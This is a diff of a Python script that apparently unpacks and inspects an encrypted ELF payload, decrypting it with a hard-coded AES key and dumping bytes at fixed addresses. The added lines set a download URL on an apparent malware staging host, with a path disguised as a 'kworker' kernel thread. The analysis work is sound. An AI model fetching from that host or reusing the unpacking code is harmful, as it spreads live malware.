@@ -1,29 +1,10 @@
-ho=u32(b,len(b)-8);hdr=b[ho:ho+92];L2=u32(hdr,0xc);T=b[ho-1057:ho];Oo=ho-1057-L2
-P('HO %x MG %x M4 %d M5 %d LEN %x L2 %x'%(ho,u32(hdr,0),u32(hdr,4),u32(hdr,8),u32(hdr,0xc),L2))
-P('T0 '+HX(T[:10])+' OO %x'%Oo)
-Pd=T[10:]
-P('PLEN '+str(len(Pd))+' P16 '+HX(Pd[:16])+' PTAG '+HX(Pd[-16:]))
-K0='e202e1d5c1bcf04a19ca4ac709c9648779f0142b9158eed2d082d48e80aa975a'
-nz=HX(hdr[0x10:0x1c])
-open(B+'/ct.bin','wb').write(b[Oo:Oo+L2])
-sh('openssl enc -aes-256-ctr -K '+K0+' -iv '+nz+'00000002 -in '+B+'/ct.bin -out '+B+'/inner.elf')
-e=open(B+'/inner.elf','rb').read() if os.path.exists(B+'/inner.elf') else b''
-P('INNER '+str(len(e))+' '+HS(e)+' '+HX(e[:4]))
-if len(e)!=7777265 or HS(e)!='e3bc96faa947859607a83ea368f5c73309f8aa365bcb9599b87d524ed927930b8':
- P('INNER_BAD');sys.exit(0)
-ph=struct.unpack('<Q',e[0x20:0x28])[0];pes=struct.unpack('<H',e[0x36:0x38])[0];pn=struct.unpack('<H',e[0x38:0x3a])[0]
-def v2o(v):
- for i in range(pn):
-  p=ph+i*pes
-  if struct.unpack('<I',e[p:p+4])[0]!=1:continue
-  off=struct.unpack('<Q',e[p+8:p+16])[0];va=struct.unpack('<Q',e[p+16:p+24])[0];fs=struct.unpack('<Q',e[p+32:p+40])[0]
-  if va<=v<va+fs:return off+v-va
- return None
-def rd(v,n):
- o=v2o(v)
- return e[o:o+n] if o is not None else b''
-P('F968a48 '+HX(rd(0x968a48,4))+' RK9681b0 '+HX(rd(0x9681b0,4)))
-P('C95b8b8 '+HX(rd(0x95b8b8,16))+' K510991 '+HX(rd(0x510991,9)))
-P('DEF '+HX(rd(0x4c9a20,32)))
-P('S799 '+repr(rd(0x510799,40))+' S7a8 '+repr(rd(0x5107a8,24)))
-P('C95bd30 '+HX(rd(0x95bd30,16))+' C95bd78 '+HX(rd(0x95bd78,16)))
+def HS(s):return hashlib.sha256(s).hexdigest()
+def HX(s):
+ h=binascii.hexlify(s)
+ return h if isinstance(h,str) else h.decode()
+def u32(x,o):return struct.unpack('<I',x[o:o+4])[0]
+P('OSSL '+sh('openssl version 2>&1')[:50])
+P('OBJ '+sh('which objdump 2>&1')[:40])
+U='https://ddoo.tmptmptmpdd222.com:2083/ig9g6xcu844plvtywh21yruezj/kworker-u8-ac0e'
+S=B+'/s.bin'
+for k in range(4):
